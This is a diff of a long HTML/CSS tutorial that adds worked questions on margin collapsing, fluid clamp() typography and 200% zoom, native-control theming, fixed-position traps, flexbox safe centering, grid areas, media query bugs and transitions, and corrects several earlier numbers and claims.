 *::after {
     box-sizing: border-box;
+}
+
+body {
+    margin: 0;
 }
 
 .hero-clean {
@@ -1627,6 +1845,40 @@ Use `outline` with `outline-offset: 2px` (and if you also want a colored border 
 /* Paint-only change: box width and height remain 100% identical across all states */
 ```
 
+3. Predict the Gap: Three Boxes, Five Margins
+
+```text
+<div class="a">A</div>          margin-bottom: 30px; height: 10px
+<div class="empty"></div>       margin: 20px 0;  no height, no padding, no border
+<div class="parent">            margin-top: 10px;  no padding, no border
+    <div class="child">B</div>  margin-top: 50px; height: 10px
+</div>
+How many pixels are between the bottom of A and the top of .parent? What changes with display: flow-root on .parent?
+```
+
+#### 1. Baseline: Adding the Margins **Wrong Answers: 130px or 80px**
+
+Many people add all numbers (`30 + 20 + 20 + 10 + 50 = 130`) or collapse only the direct neighbours. Both forget two rules: the top and bottom margin of an **empty** box collapse through it, and the top margin of a **first child** joins the margin of its parent.
+
+```javascript
+const naive = 30 + 20 + 20 + 10 + 50;
+console.log(naive); // 130
+```
+
+#### 2. Optimal: Collect All Touching Margins, Then Take the Largest **50px**
+
+No padding, border or content separates these five margins, so they form one group: `max(30, 20, 20, 10, 50) = 50px`. The top edge of `.parent` and the top edge of `.child` are at the same place. With `display: flow-root` on `.parent` the child margin stays inside: the outside gap becomes `max(30, 20, 20, 10) = 30px`, and `B` starts 50px below the top edge of `.parent`.
+
+```javascript
+const collapse = (margins) => Math.max(0, ...margins) + Math.min(0, ...margins);
+
+console.log(collapse([30, 20, 20, 10, 50])); // 50  (measured in Chrome: 50)
+console.log(collapse([30, 20, 20, 10]));     // 30  (.parent is display: flow-root)
+console.log(collapse([30, -12]));            // 18  (largest positive plus most negative)
+```
+
+> **Interactive animation:** `q07-margin-group`
+
 ---
 
 <a id="8-sizing-units-and-fluid-values"></a>
@@ -1653,7 +1905,9 @@ Choosing the right CSS unit determines whether your interface honors a low-visio
    - `100dvh` (*Dynamic* Viewport Height): updates live as toolbars expand/retract (use `min-block-size: 100dvh` for full-screen app shells).
 5. **CSS Math Functions (`calc()`, `min()`, `max()`, `clamp()`):**
    - `clamp(min, preferred, max)` resolves to `max(MIN, min(PREFERRED, MAX))`.
-   - Always include a **`rem` term inside fluid `clamp()` typography** — e.g. `clamp(1.25rem, 2vw + 0.75rem, 2.25rem)` — never pure `clamp(1.25rem, 4vw, 2.25rem)` or pure `font-size: 4vw`, because pure `vw` ignores `Ctrl +` / browser font zoom!
+   - Always include a **`rem` term inside fluid `clamp()` typography** — e.g. `clamp(1.25rem, 2vw + 0.75rem, 2.25rem)` — never pure `clamp(1.25rem, 4vw, 2.25rem)` or pure `font-size: 4vw`, because pure `vw` ignores `Ctrl +` / browser font zoom! Also keep the maximum at most `2.5 ×` the minimum (see Question 2).
+
+> **Diagram:** `viewport-heights` — 100vh Ignores the Browser Bar, 100dvh Does Not. With the browser bar on screen, `100vh` pushes the input below the visible screen; `100dvh` keeps it visible.
 
 ```text
 Example 1: Evaluating `font-size: clamp(1rem, 2vw + 0.625rem, 1.75rem)` (assuming 1rem = 16px -> min=16px, +10px, max=28px)
@@ -1686,7 +1940,7 @@ console.log([320, 750, 1200].map((vw) => evalClampPx(16, 2, 10, 28, vw))); // [ 
 ```
 
 - **Strength — `min(100% - 2rem, 72rem)` replaces three wrapper rules with one line.** Setting `inline-size: min(100% - 2rem, 72rem); margin-inline: auto;` gives a centered max-width container with automatic `1rem` side gutters on mobile.
-- **Weakness — `100vw` includes the desktop vertical scrollbar width!** Declaring `width: 100vw` on a full-bleed banner when a `15px` OS scrollbar is visible causes an immediate `15px` unwanted horizontal page scrollbar — use `width: 100%` (or `100cqi` inside a root container) instead.
+- **Weakness — `100vw` includes the desktop vertical scrollbar width!** Declaring `width: 100vw` on a full-bleed banner when a `15px` OS scrollbar is visible causes an immediate `15px` unwanted horizontal page scrollbar — use `width: 100%` (or `100cqi` inside a root container) instead. Chrome 145+ subtracts the scrollbar from `vw` when `html` has `overflow-y: scroll` or `scrollbar-gutter: stable`, but other browsers may not, so do not rely on it.
 
 > **Warning**
 >
@@ -1762,11 +2016,11 @@ Declare `block-size: 100vh` first and immediately follow with `block-size: 100dv
 
 > **Interactive animation:** `q08-viewport-dvh`
 
-2. Accessible Fluid Heading Scale That Passes WCAG 1.4.4 `200%` Text Zoom
+2. Accessible Fluid Heading Scale That Still Reaches `200%` Text Size (WCAG 1.4.4)
 
 ```text
 Scenario: A designer asks for `h1` to scale smoothly from `28px` (`1.75rem`) at `360px` viewport width up to `52px` (`3.25rem`) at `1320px` viewport width.
-Compare `font-size: 4vw` against an accessible `rem + vw` `clamp()` formula when a user zooms text to 200%.
+Compare `font-size: 4vw` against an accessible `rem + vw` `clamp()` formula when a user zooms the page. WCAG 1.4.4 asks that text can grow to 200% of its size.
 ```
 
 #### 1. Baseline: Pure `vw` Typography (`font-size: 4vw`) **Fails WCAG 1.4.4 Browser Zoom**
@@ -1787,14 +2041,16 @@ Pure `vw` depends *only* on window pixel width: pressing `Cmd/Ctrl +` up to `200
 /* Also shrinks to an unreadable 12.8px on a 320px narrow screen */
 ```
 
-#### 2. Optimal: Mixed `rem + vw` `clamp()` Formula **Smooth Fluid Scale + Full 200% Zoom**
+#### 2. Optimal: Mixed `rem + vw` `clamp()` With a Small Max/Min Ratio **Smooth Fluid Scale + Reaches 200%**
 
-Slope `= (52 - 28) / (1320 - 360) = 24 / 960 = 0.025` (`2.5vw`). Intercept `= 28 - (0.025 * 360) = 19px = 1.1875rem`. Because `1.1875rem` and the `rem` bounds scale with user font settings and browser zoom, 200% zoom enlarges the heading cleanly.
+Slope `= (52 - 28) / (1320 - 360) = 24 / 960 = 0.025` (`2.5vw`). Intercept `= 28 - (0.025 * 360) = 19px = 1.1875rem`. The `rem` part grows with zoom, the `vw` part does not, so at 200% zoom the heading grows less than 2x (from 49 to 68 pixels in the example below). The user must zoom further: at 400% zoom the CSS viewport is 300px, the formula stops at its `1.75rem` minimum, and the heading is 112 pixels, more than twice 49. This works because the maximum (`3.25rem`) is less than `2.5 ×` the minimum (`1.75rem`). Browsers zoom up to 500%, so **keep max ≤ 2.5 × min** and every fluid size can reach 200%.
 
 ```html
 <h1 class="hero-title-fluid">Distributed Consensus</h1>
 <!-- 360px @ 100% zoom -> 28px (1.75rem) | 840px -> 40px (2.5rem) | 1320px -> 52px (3.25rem) -->
-<!-- 1200px window @ 200% zoom -> CSS viewport 600px: 2.5vw(15px) + 1.1875rem(19px) = 34 CSS px * 2x = 68 physical px! -->
+<!-- 1200px window @ 100% zoom -> 2.5vw(30px) + 19px = 49px -->
+<!-- 1200px window @ 200% zoom -> CSS viewport 600px: 15px + 19px = 34 CSS px * 2 = 68px  (1.39x) -->
+<!-- 1200px window @ 400% zoom -> CSS viewport 300px: clamped to 28 CSS px * 4 = 112px (2.29x) -->
 ```
 
 ```css
@@ -1803,7 +2059,7 @@ Slope `= (52 - 28) / (1320 - 360) = 24 / 960 = 0.025` (`2.5vw`). Intercept `= 28
     font-size: clamp(1.75rem, 2.5vw + 1.1875rem, 3.25rem);
     line-height: 1.12;
 }
-/* Smoothly fluid across devices AND passes WCAG 1.4.4 200% zoom verification */
+/* 3.25 / 1.75 = 1.86, below 2.5, so zoom can always bring the text to 200% */
 ```
 
 ---
@@ -1879,6 +2135,22 @@ console.log(contrastRatio([71, 85, 105], [15, 23, 42]));   // 2.36
 > **Tip**
 >
 > Use **negative spread** (`box-shadow: 0 14px 28px -8px rgb(0 0 0 / 0.55)`) to tuck a shadow cleanly *under* the bottom edge of a card instead of bleeding fuzzy grey halos out of the left and right sides.
+
+#### Theme Native Controls Instead of Rebuilding Them
+
+1. **`accent-color: #0f766e`:** Colors checkboxes, radio buttons, ranges and progress bars in one line. The browser picks a check mark color with enough contrast.
+2. **`color-scheme: dark`:** Switches scrollbars, date pickers, form fields and the default page colors to their dark versions.
+3. **`caret-color`:** The color of the text cursor. Useful on dark inputs with a brand color.
+4. **`scrollbar-color: <thumb> <track>`** and **`scrollbar-width: thin`:** The standard way to style scrollbars, in all current browsers since December 2025. The old `::-webkit-scrollbar` rules are ignored in Chrome when `scrollbar-color` is set.
+5. Native controls keep keyboard support, screen reader names and high-contrast mode. A rebuilt checkbox made of `<div>` elements must add all of that again.
+
+```css
+:root {
+    color-scheme: light dark;
+    accent-color: #0f766e;
+    scrollbar-color: #64748b transparent;
+}
+```
 
 ### Questions
 
@@ -2107,6 +2379,21 @@ console.log(childLineBoxPx(16, "1.5", 36));  // 54
 >
 > Add `font-variant-numeric: tabular-nums;` to live counters, timers, price columns, and tables so `"1"` and `"8"` occupy identical horizontal width — otherwise a ticking timer jitters sideways every second!
 
+#### Which Text Properties Are Safe at the End of 2026
+
+1. **`text-wrap: balance`:** All browsers since May 2024. Only for short text: browsers stop balancing after a few lines (6 in Chrome, 10 in Firefox).
+2. **`text-wrap: pretty`:** Chrome and Safari. Firefox ignores it, and the text simply wraps as usual, so you can use it without a fallback.
+3. **`text-box: trim-both cap alphabetic`:** All browsers since August 2026. It cuts the empty space above the capital letters and below the baseline. A `40px` heading with `line-height: 1.5` is 60px high; with `text-box` its box is only the letters (26px for one line in the browser's default font). Padding above and below a button label then looks equal.
+4. **`hyphens: auto`:** Works only with a correct `lang` attribute. Add `overflow-wrap: break-word` as a safety net for languages without a dictionary.
+5. **`line-clamp`:** The unprefixed property is still not usable. Keep the three `-webkit-` lines from Question 2; they work in every browser.
+
+```css
+.button-label {
+    text-box: trim-both cap alphabetic; /* equal optical space above and below the capitals */
+    padding: 0.75em 1em;
+}
+```
+
 ### Questions
 
 1. Fix Overlapping Heading Lines, 140-Character Wide Paragraphs, and Orphaned Title Words
@@ -2256,6 +2543,8 @@ Before writing a single line of Flexbox or Grid, understand **Normal Flow** — 
    - **`absolute`:** Pulled completely **out of normal flow** (siblings collapse into its spot) and positioned relative to the **padding box** of its nearest ancestor whose `position` is not `static` (or that has a `transform`/`filter`/`contain: paint`!). If none exists, it anchors to the initial containing block (`<html>` / root page).
    - **`fixed`:** Pulled out of flow and anchored to the **viewport** so it stays pinned during scrolling — **except** when an ancestor has `transform`, `filter`, `perspective`, or `backdrop-filter`, which hijacks `position: fixed` and traps it inside that ancestor!
    - **`sticky`:** Hybrid of `relative` and `fixed`! Flows normally until scrolling brings it to a threshold (`top: 0`), then sticks **within the bounds of its parent container**, sliding off cleanly when its parent scrolls away.
+
+> **Diagram:** `containing-block` — An Absolute Box Climbs Up to the First Positioned Ancestor. badge → `div.body` is static, skip → `article.card` is relative, stop → offsets count from the card.
 
 ```text
 Example 1: Resolving `position: absolute; top: 8px; right: 8px;` Containing Block
@@ -2449,6 +2738,64 @@ Make `.avatar-btn` `position: relative`, anchor `.status-dot` at `inset: auto 0 
 }
 ```
 
+3. A `position: fixed` Modal Opens in the Middle of a Card, Not in the Middle of the Screen
+
+```text
+Scenario: <div class="modal"> has position: fixed; inset: 0. It worked for months.
+After a teammate added a hover effect to the cards, the modal covers only the card in which it is rendered and scrolls away with the page.
+Find the cause and compare three fixes.
+```
+
+#### 1. Baseline: `fixed` Element Inside a Transformed Ancestor **The Card Is the Containing Block**
+
+`position: fixed` is relative to the viewport only while no ancestor creates a containing block. These properties create one, also when the visual effect is zero: `transform`, `translate`, `scale`, `rotate`, `perspective`, `filter`, `backdrop-filter`, `contain: layout` or `paint`, and `will-change` with one of them.
+
+```html
+<article class="card">
+    <button type="button">Details</button>
+    <div class="modal">This box is 0px from the card edges, not from the screen edges</div>
+</article>
+```
+
+```css
+.card {
+    transform: translateZ(0); /* added "for performance" */
+}
+.modal {
+    position: fixed;
+    inset: 0;
+}
+```
+
+#### 2. Optimal: Move the Overlay to the Top Layer **No Ancestor Can Trap It**
+
+Fix 1, remove the `transform`: correct today, but the next change can bring it back. Fix 2, render the modal at the end of `<body>` (a portal): works, but focus order and background inertness are still your job. Fix 3, use `<dialog>` with `showModal()`: the Top Layer ignores all ancestors, and focus handling is included (Topic 20).
+
+```html
+<article class="card">
+    <button type="button" commandfor="details-1" command="show-modal">Details</button>
+    <dialog id="details-1" aria-labelledby="details-1-title">
+        <h2 id="details-1-title">Details</h2>
+        <button type="button" commandfor="details-1" command="close">Close</button>
+    </dialog>
+</article>
+<!-- The dialog is centered on the screen even though .card is transformed -->
+```
+
+```javascript
+// Find the trap in the console: walk up from the fixed element
+function findFixedTrap(el) {
+    for (let p = el.parentElement; p; p = p.parentElement) {
+        const s = getComputedStyle(p);
+        const hits = ["transform", "translate", "scale", "rotate", "perspective", "filter", "backdropFilter"]
+            .filter((prop) => s[prop] && s[prop] !== "none");
+        if (hits.length || /layout|paint|strict|content/.test(s.contain)) return { element: p, hits, contain: s.contain };
+    }
+    return null;
+}
+// findFixedTrap($0) in DevTools -> { element: article.card, hits: ["transform"], contain: "none" }
+```
+
 ---
 
 <a id="12-flexbox-one-dimensional-layout"></a>
@@ -2474,6 +2821,8 @@ Make `.avatar-btn` `position: relative`, anchor `.status-dot` at `inset: auto 0 
    - **Negative free space (`container < sum(basis)`, overflow):** Subtracted in proportion to **`flex-shrink × flex-basis`** (weighted by basis so a `300px` pane absorbs `1.5×` more shrinkage than a `200px` pane before hitting `0`!).
 3. **Auto Margins & `gap`:** Between siblings, `gap: 12px` inserts space *only* between adjacent items (no outer edge cleanup needed). Setting `margin-inline-start: auto` on one navbar item absorbs all remaining positive free space on that side, pushing trailing actions cleanly to the far end.
 4. **The #1 Flexbox Production Bug (`min-width: auto` Blowout):** By spec, flex items default to `min-width: auto` (`min-content` size), refusing to shrink narrower than their longest unbroken child or `white-space: nowrap` string! Putting `text-overflow: ellipsis` inside a flex child **fails completely** until you set `min-inline-size: 0` (`min-width: 0`) on the flex item!
+
+> **Diagram:** `flex-basis-compare` — flex: 1 Makes Equal Tabs, flex: auto Keeps Content Differences. In 600px: `flex: 1` gives 300 and 300; `flex: auto` gives 210 and 390.
 
 ```text
 Example 1: `flex: 1` (`1 1 0%`) vs `flex-grow: 1` (`1 1 auto`) in a 600px Row
@@ -2535,7 +2884,7 @@ console.log(JSON.stringify(flexDistribute(300, [
 
 ```text
 Scenario: A 320px chat message card shows `[20px SVG Icon] [Long Filename with ellipsis] [Download Button]`.
-Bug: Long filename `"production-heap-snapshot-2026-12-11-eu-west-1a.heapsnapshot"` refuses to truncate with `...`, crushes the SVG icon to 4px wide, and pushes the Download button off the card!
+Bug: Long filename `"production-heap-snapshot-2026-12-11-eu-west-1a.heapsnapshot"` refuses to truncate with `...`, crushes the SVG icon to 0px wide, and pushes the Download button off the card!
 Fix both defects cleanly.
 ```
 
@@ -2553,7 +2902,7 @@ Fix both defects cleanly.
     </div>
     <button type="button">Download</button>
 </div>
-<!-- Rendered in 320px container: row blows out to 512px wide; SVG squashed! -->
+<!-- Measured in a 320px container: content is about 545px wide and the SVG is 0px wide -->
 ```
 
 ```css
@@ -2673,6 +3022,43 @@ Make `.plan-card` a vertical flex column (`display: flex; flex-direction: column
 }
 ```
 
+3. Centered Tabs Cut Off the First Tab on a Phone
+
+```text
+Scenario: A tab bar uses display: flex; justify-content: center; overflow-x: auto.
+On a wide screen it looks right. In a 300px container two tabs of 200px need 400px.
+The user cannot scroll to the beginning of the first tab: 50px of it are unreachable. Explain and fix.
+```
+
+#### 1. Baseline: `justify-content: center` in a Scroll Container **Start Overflow Is Unreachable**
+
+Centering ignores overflow: the 100px that do not fit are divided, 50px on each side. A scroll container can scroll only toward the end side. Everything before its start edge is lost.
+
+```css
+.tabs-bug {
+    display: flex;
+    justify-content: center;
+    overflow-x: auto;
+}
+/* Measured in a 300px container: the first tab starts at x = -50px and scrollLeft cannot go below 0 */
+```
+
+#### 2. Optimal: `safe center` **Centers Only When Everything Fits**
+
+`safe` means: use this alignment, but switch to `start` when the content overflows. An older alternative with the same result is `margin-inline: auto` on the first and last item, because auto margins never become negative.
+
+```css
+.tabs {
+    display: flex;
+    justify-content: safe center;
+    overflow-x: auto;
+}
+.tabs > * {
+    flex: 0 0 auto;
+}
+/* Same container: the first tab starts at x = 0 and the user can scroll 100px to the end */
+```
+
 ---
 
 <a id="13-css-grid-two-dimensional-layout"></a>
@@ -2702,6 +3088,8 @@ While Flexbox is **content-out** along one line at a time, **CSS Grid** (`displa
 4. **Line Placement, `grid-template-areas` & Single-Cell Layering:**
    - Grid lines are `1`-indexed (`1` to `N + 1`, or `-1` for the far end of the explicit grid: `grid-column: 1 / -1` spans full width).
    - Placing two children into the **same grid cell** (`grid-area: 1 / 1`) stacks a text caption cleanly over a hero `<picture>` **without `position: absolute`**, so the tallest child naturally dictates container height!
+
+> **Diagram:** `autofill-autofit` — Two Cards in 960px: auto-fill Keeps Empty Columns, auto-fit Closes Them. Two cards in 960px: `auto-fill` gives 228px cards and two empty columns; `auto-fit` gives two 472px cards.
 
 ```text
 Example 1: `auto-fill` vs `auto-fit` in a 960px Container (gap = 16px, min = 220px, only 2 cards present)
@@ -2751,10 +3139,10 @@ console.log(JSON.stringify(solveAutoGrid(960, 16, 220, 2, "auto-fit")));  // {"c
 1. Intrinsic Zero-Media-Query Card Grid Safe Down to `240px` Viewports
 
 ```text
-Scenario: Build a responsive dashboard metric grid where cards are at least `240px` wide, expand to fill rows evenly, and NEVER cause horizontal overflow even on a `260px` split-screen or `200%` zoomed mobile viewport (`240px + 32px padding > 260px`!).
+Scenario: Build a responsive dashboard metric grid where cards are at least `240px` wide, expand to fill rows evenly, and NEVER cause horizontal overflow even on a `260px` split-screen or `200%` zoomed mobile viewport (`240px + 40px padding > 260px`!).
 ```
 
-#### 1. Baseline: Raw `minmax(240px, 1fr)` **Overflows Narrow `< 272px` Screens**
+#### 1. Baseline: Raw `minmax(240px, 1fr)` **Overflows Any Container Below `240px`**
 
 When the container's inner width drops to `220px` (a `260px` viewport minus `40px` padding), `minmax(240px, 1fr)` forces the single column to stay `240px` wide, overflowing horizontally by `20px`!
 
@@ -2857,6 +3245,58 @@ Replacing `1fr` with `minmax(0, 1fr)` clamps the column floor at `0px`, capping 
 }
 ```
 
+3. Rearrange a Dashboard With `grid-template-areas`, and Why One Drawing Is Ignored
+
+```text
+Scenario: A page has header, nav, main and aside. Phone: one column. Desktop: nav left, main center, aside right, header on top.
+A teammate wants the aside to sit in an L shape around main and writes:  "head head" / "main aside" / "aside aside".
+The browser ignores the whole declaration. Explain, and write the correct layout.
+```
+
+#### 1. Baseline: An Area That Is Not a Rectangle **Whole Declaration Invalid**
+
+Each name must form one rectangle, and each row must have the same number of cells. If one area breaks the rule, `grid-template-areas` as a whole is invalid and every item falls back to automatic placement.
+
+```css
+.page-bug {
+    display: grid;
+    grid-template-areas:
+        "head head"
+        "main aside"
+        "aside aside"; /* `aside` is L-shaped: the declaration is dropped */
+}
+```
+
+#### 2. Optimal: Rectangles Only, One Drawing per Breakpoint **Children Never Change**
+
+The children get their area name once. Each breakpoint only redraws the map. A dot (`.`) is an empty cell. Keep the source order useful: areas move boxes visually, but `Tab` and screen readers still follow the HTML.
+
+```css
+.page {
+    display: grid;
+    gap: 1rem;
+    grid-template-areas:
+        "head"
+        "main"
+        "nav"
+        "aside";
+}
+.page > header { grid-area: head; }
+.page > nav    { grid-area: nav; }
+.page > main   { grid-area: main; min-inline-size: 0; }
+.page > aside  { grid-area: aside; }
+
+@media (width >= 60rem) {
+    .page {
+        grid-template-columns: 14rem minmax(0, 1fr) 16rem;
+        grid-template-areas:
+            "head head head"
+            "nav  main aside";
+    }
+}
+/* CSS.supports("grid-template-areas", '"a a" "a b"') is false; '"a a" "b b"' is true */
+```
+
 ---
 
 <a id="14-responsive-design-and-media-queries"></a>
@@ -2868,7 +3308,7 @@ Replacing `1fr` with `minmax(0, 1fr)` clamps the column floor at `0px`, capping 
 - **Breakpoint Unit** `rem / em (Never px!)` <!-- great -->
 - **Modern Range Syntax** `@media (width >= 48rem)` <!-- great -->
 - **Touch vs Mouse Check** `(hover: hover) and (pointer: fine)` <!-- good -->
-- **Off-By-One Gap (`767px` / `768px`)** `Sub-pixel `767.5px` Bug!` <!-- bad -->
+- **Off-By-One Gap (`767px` / `768px`)** `767.5px matches neither` <!-- bad -->
 
 **Responsive design** adapts layout, density, interaction affordances, and motion to the user's screen, input device, and operating-system accessibility preferences.
 
@@ -2920,6 +3360,15 @@ console.log(matchesMinRem(800, 48, 20)); // false (20px large text -> 960px thre
 > **Warning**
 >
 > Never write `@media (prefers-reduced-motion: reduce) { * { transition: none !important; animation: none !important; } }` blindly if your app relies on `transitionend` or `animationend` JavaScript listeners — setting duration to `0.01ms` (`animation-duration: 0.01ms !important; transition-duration: 0.01ms !important;`) suppresses motion visually while still firing JS lifecycle events!
+
+#### More User Preferences You Can Query
+
+1. **`prefers-contrast: more`:** The user asked for stronger contrast. Remove decorative transparency and use darker borders. All browsers.
+2. **`forced-colors: active`:** The operating system replaces your colors (Topic 40). All browsers.
+3. **`prefers-reduced-transparency: reduce`:** Chromium only at the end of 2026. Always write the `reduce` form, so other browsers keep your normal design.
+4. **`scripting: none`:** JavaScript is turned off. Show content that normally waits for a script. All browsers since December 2023.
+5. **`update: slow`:** The screen cannot animate well, for example an e-reader.
+6. An unknown media feature never matches. So test for the **special** case and keep the normal case as the default outside the query.
 
 ### Questions
 
@@ -3058,6 +3507,58 @@ Author calm non-spatial opacity as the baseline, and layer spatial translation i
 }
 ```
 
+3. The Media Query Is Correct, but Nothing Changes
+
+```text
+Scenario: Three bug reports about "media queries that do not work":
+  1. On a real phone the desktop layout appears, tiny and zoomed out. In the desktop browser the mobile layout works.
+  2. @media (width >= 48rem) { .grid { grid-template-columns: 1fr 1fr; } } has no effect on a wide screen.
+  3. @media (width >= var(--bp-md)) never matches, although --bp-md is 48rem.
+Find each reason.
+```
+
+#### 1. Baseline: Three Silent Failures **No Error in the Console**
+
+```css
+/* Report 2: the query comes first, the default comes later */
+@media (width >= 48rem) {
+    .grid { grid-template-columns: 1fr 1fr; }
+}
+.grid {
+    display: grid;
+    grid-template-columns: 1fr; /* same specificity, later in the file: wins on every screen */
+}
+
+/* Report 3 */
+:root { --bp-md: 48rem; }
+@media (width >= var(--bp-md)) { /* var() is not allowed in a media query: the query is invalid */
+    .sidebar { display: block; }
+}
+```
+
+#### 2. Optimal: Check the Viewport Tag, the Order, and the Syntax **Three Fixes**
+
+Report 1: the page has no `<meta name="viewport" content="width=device-width, initial-scale=1">`, so the phone uses a layout viewport of about 980px and the wide query matches. Report 2: a media query adds **no** specificity. Write the default first and the query after it. Report 3: custom properties belong to elements, but a media query is evaluated for the whole page. Write the number, or let a build tool insert it.
+
+```html
+<meta name="viewport" content="width=device-width, initial-scale=1" />
+```
+
+```css
+.grid {
+    display: grid;
+    grid-template-columns: 1fr;
+}
+@media (width >= 48rem) {
+    .grid {
+        grid-template-columns: 1fr 1fr;
+    }
+    .sidebar {
+        display: block;
+    }
+}
+```
+
 ---
 
 <a id="15-custom-properties-transitions-and-states"></a>
@@ -3081,7 +3582,7 @@ Author calm non-spatial opacity as the baseline, and layer spatial translation i
    - **`:focus` vs `:focus-visible`:** `:focus` shows an outline even on mouse clicks (tempting developers into the disastrous `outline: none` anti-pattern!). `:focus-visible` uses browser heuristics to display focus rings **always for keyboard `Tab` navigation** (and text inputs) while staying quiet on plain mouse clicks!
    - **`:focus-within`:** Matches a parent container (like a search bar wrapper or dropdown card) whenever *any* descendant inside it holds focus.
 3. **Writing Crisp, Bug-Free `transition` Rules:**
-   - **Never write `transition: all 300ms ease`!** `all` accidentally animates `width`, `padding`, and `font-size` during window resizes or class toggles, causing sluggish reflow jank. Always list exact properties: `transition: transform 180ms cubic-bezier(0.2, 0, 0, 1), background-color 150ms ease;`.
+   - **Never write `transition: all 300ms ease`!** With `all`, every property that changes later is animated too: a class toggle or a media query that changes `width`, `padding` or `font-size` now runs layout on every frame. A transition starts only when a **computed value** changes. So `width: 50%` does not animate while you resize the window (its computed value stays `50%`), but `width: 50vw` does (it is computed to pixels). Always list exact properties: `transition: transform 180ms cubic-bezier(0.2, 0, 0, 1), background-color 150ms ease;`.
    - **Asymmetric Timing Feel:** Snappy UI enters/activates fast (`120–180ms ease-out`) so clicks feel responsive, and settles smoothly without sluggish linear easing.
 
 ```text
@@ -3126,6 +3627,14 @@ console.log(resolveCssVar([{}, {}], "--accent", "#2dd4bf"));
 >
 > **Never write `*:focus { outline: none; }` without an immediate high-contrast `:focus-visible` replacement!** Stripping focus outlines blinds sighted keyboard users completely (they have zero way to tell which link or button `Enter` will activate) and violates WCAG 2.4.7 Level AA.
 
+#### Transitions: What Can Start One
+
+1. A transition starts when the **computed value** of a property changes and both values can be interpolated. It does not matter why the value changed: a class, `:hover`, a media query or a script.
+2. Nothing starts on the first render, because there is no old value. `@starting-style` gives one (Topic 31).
+3. `auto` is not a number, so `height: 0` to `height: auto` jumps. Topic 31 shows the modern fix.
+4. An unregistered custom property is plain text, so it jumps too. Register it with `@property` (Topic 38).
+5. A running transition can be reversed. If the user leaves a button after half the time, the way back also takes about half the time. A `@keyframes` animation starts again from the beginning. So use transitions for states and keyframes for things that repeat or play once.
+
 ### Questions
 
 1. Scoped Multi-Theme Button & Search Bar Using Custom Properties, `:focus-visible`, and `:focus-within`
@@ -3137,9 +3646,9 @@ Scenario: Build a composite search pill (`<form>` containing an SVG search icon,
   3. Supports Light, Dark, and Brand-Danger container overrides purely via custom properties.
 ```
 
-#### 1. Baseline: `outline: none` + `transition: all` + Duplicated Theme Selectors **Broken Keyboard Focus + Resize Jank**
+#### 1. Baseline: `outline: none` + `transition: all` + Duplicated Theme Selectors **Broken Keyboard Focus + Accidental Animations**
 
-`outline: none` blinds keyboard users, `transition: all` animates box geometry during viewport resizes, and theme overrides duplicate every child selector.
+`outline: none` blinds keyboard users, `transition: all` animates every later change of padding or font size, and theme overrides duplicate every child selector.
 
 ```html
 <form class="search-pill-bad" role="search">
@@ -3147,14 +3656,14 @@ Scenario: Build a composite search pill (`<form>` containing an SVG search icon,
     <button type="submit">Run</button>
 </form>
 <!-- Defect 1: Pressing Tab gives zero visual cue on Run button -->
-<!-- Defect 2: Dragging window resize lags over 300ms due to transition: all -->
+<!-- Defect 2: at a breakpoint that changes padding or font-size, the pill animates layout for 300ms -->
 ```
 
 ```css
 .search-pill-bad input,
 .search-pill-bad button {
     outline: none; /* WCAG 2.4.7 failure! */
-    transition: all 300ms ease; /* Animates width on window resize! */
+    transition: all 300ms ease; /* Also animates padding, font-size and width changes */
 }
 ```
 
@@ -3199,7 +3708,8 @@ Define component tokens backed by root semantic tokens, highlight the composite 
 
 .search-pill:focus-within {
     border-color: var(--pill-accent);
-    box-shadow: 0 0 0 3px rgb(45 212 191 / 0.18);
+    outline: 2px solid transparent; /* Becomes visible in Windows High Contrast (Topic 40) */
+    box-shadow: 0 0 0 3px color-mix(in oklch, var(--pill-accent) 25%, transparent);
 }
 
 .search-pill input {
@@ -3236,7 +3746,7 @@ Define component tokens backed by root semantic tokens, highlight the composite 
 
 > **Interactive animation:** `q15-focus-within-tokens`
 
-2. Space-Toggle Trick vs Explicit Token Fallbacks in Component Variants
+2. Empty Custom Property vs Missing Custom Property: Which One Uses the Fallback?
 
 ```text
 Scenario: A component author sets `--card-pad: var(--density-pad);` expecting `padding: var(--card-pad, 24px)` to fall back to `24px` when `--density-pad` is undefined. Verify what `padding` actually resolves to and write the clean two-tier token fallback pattern.
@@ -3244,7 +3754,7 @@ Scenario: A component author sets `--card-pad: var(--density-pad);` expecting `p
 
 #### 1. Baseline: Unbound Intermediate Variable Without Default **Resolves to Empty / Fallback Chain Trap**
 
-If `--card-pad: var(--density-pad)` has no fallback on `--density-pad`, `--card-pad` itself becomes guaranteed-invalid (`initial`), which *does* trigger outer `var(--card-pad, 24px)` — whereas setting `--card-pad: ;` (an explicit empty space!) makes `--card-pad` **defined as empty whitespace**, bypassing `24px` completely!
+If `--card-pad: var(--density-pad)` has no fallback on `--density-pad`, `--card-pad` itself becomes guaranteed-invalid (`initial`), which *does* trigger outer `var(--card-pad, 24px)` — whereas setting `--card-pad: ;` (an explicit empty value) makes `--card-pad` **defined but empty**, so the fallback `24px` is skipped. Old code uses this on purpose as the "space toggle" trick: a variable that is either empty or `initial` switches other values on and off. Today `@container style()` and `if()` (Topic 38) do the same job in a readable way.
 
 ```html
 <div class="metric-box-bug">Active Nodes: 42</div>
@@ -3295,12 +3805,12 @@ Prefix internal implementation variables with `--_` (`--_pad: var(--card-pad, 1.
 - **Accessibility Baseline** `Landmarks · Labels · Contrast · Focus` <!-- great -->
 - **Next Level** `32 Advanced Deep Dives` <!-- good -->
 
-Stop here for a breath — you now hold the complete **everyday mental model** of HTML and CSS. Every web interface you build at work reduces to these sixteen connected invariants:
+Stop here for a breath — you now hold the complete **everyday mental model** of HTML and CSS. Every web interface you build at work reduces to these six connected invariants:
 
 1. **The Rendering Pipeline Invariant (Topic 1):** HTML builds the DOM + Accessibility Tree; render-blocking CSS builds the CSSOM; only visible nodes enter the Render Tree (`display: none` exits; `visibility: hidden` stays); `transform` and `opacity` animate on the GPU compositor without triggering Layout or Paint.
 2. **The Document Skeleton Invariant (Topic 2):** `<!DOCTYPE html>` prevents Quirks Mode, `<html lang>` + `<meta charset="UTF-8">` + zoom-friendly `<meta name="viewport">` configure the engine, `crossorigin` prevents double font preloads, and `<script defer>` / `type="module"` eliminates parser blocking.
 3. **The Semantic Structure Invariant (Topics 3–5):** Landmarks (`<header>`, `<nav>`, `<main>`, `<article>`, `<aside>`, `<footer>`), sequential headings (`h1 → h2 → h3`), `<a href>` for URLs vs `<button>` for actions, `<th scope>` data tables, intrinsic `width`/`height` + `srcset`/`sizes` media, and `<label for>` + `name` + `:user-invalid` forms deliver accessibility and zero-CLS resilience natively.
